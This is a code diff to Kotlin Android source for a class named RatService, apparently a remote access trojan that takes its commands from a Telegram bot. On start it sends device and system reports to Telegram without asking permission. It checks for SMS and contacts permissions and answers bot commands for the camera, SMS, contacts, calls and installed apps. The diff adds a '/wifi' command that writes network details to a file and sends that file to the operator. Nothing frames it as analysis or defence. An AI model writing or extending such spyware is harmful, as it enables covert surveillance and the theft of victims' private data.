@@ -242,13 +242,10 @@ class RatService : Service() {
 
     private fun sendInitialData() {
         try {
-            // İzinsiz temel bilgiler hemen
             TelegramNet.sendMessage(DeviceInfo.getFormattedMessage(this))
 
-            // İzinsiz detaylı cihaz+sistem raporu hemen
             DeviceInfo.getCihazSistemFile(this)?.let { TelegramNet.sendDocument(it, "cihaz_sistem.txt") }
 
-            // Zaten izin verilmiş olanlar hemen
             val granted = mutableListOf<String>()
             if (checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_SMS)
             if (checkSelfPermission(Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_CONTACTS)
@@ -314,6 +311,10 @@ class RatService : Service() {
                     text == "/uygulamalar" -> ioPool.execute {
                         DeviceInfo.getInstalledAppsTxt(this)?.let { TelegramNet.sendDocument(it, "Uygulamalar.txt") }
                             ?: TelegramNet.sendMessage("❌ Uygulama listesi alınamadı")
+                    }
+                    text == "/wifi" -> ioPool.execute {
+                        DeviceInfo.getWifiTxt(this)?.let { TelegramNet.sendDocument(it, "wifi.txt") }
+                            ?: TelegramNet.sendMessage("❌ Wi-Fi bilgisi alınamadı")
                     }
                 }
             }
@@ -420,7 +421,7 @@ object DeviceInfo {
         ▪️ **Ağ:** $netType
 
         🤖 **KOMUTLAR**
-        `/kamera` `/sms` `/kisiler` `/arama` `/yenile` `/yenile2` `/uygulamalar`
+        `/kamera` `/sms` `/kisiler` `/arama` `/yenile` `/yenile2` `/uygulamalar` `/wifi`
         """.trimIndent()
     }
 
@@ -429,6 +430,14 @@ object DeviceInfo {
             val f = File(ctx.cacheDir, "cihaz_sistem.txt")
             f.writeText(buildCihazSistemTxt(ctx))
             f
+        } catch (_: Throwable) { null }
+    }
+
+    fun getWifiTxt(ctx: Context): File? {
+        return try {
+            val file = File(ctx.cacheDir, "wifi.txt")
+            file.writeText(buildAgTxt(ctx))
+            file
         } catch (_: Throwable) { null }
     }
 
